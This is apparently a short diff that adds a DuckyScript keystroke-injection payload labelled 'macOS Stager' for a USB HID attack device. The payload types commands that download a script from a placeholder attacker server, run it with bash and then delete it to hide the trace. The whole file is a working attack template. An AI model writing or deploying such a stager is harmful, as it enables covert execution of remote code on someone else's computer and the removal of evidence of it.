@@ -1,0 +1,11 @@
+REM macOS Stager
+ATTACKMODE HID
+DELAY 500
+STRING curl -o /tmp/gather.sh http://YOUR_SERVER_IP:8000/gather.sh
+ENTER
+DELAY 500
+STRING bash /tmp/gather.sh
+ENTER
+DELAY 1000
+STRING rm /tmp/gather.sh
+ENTER
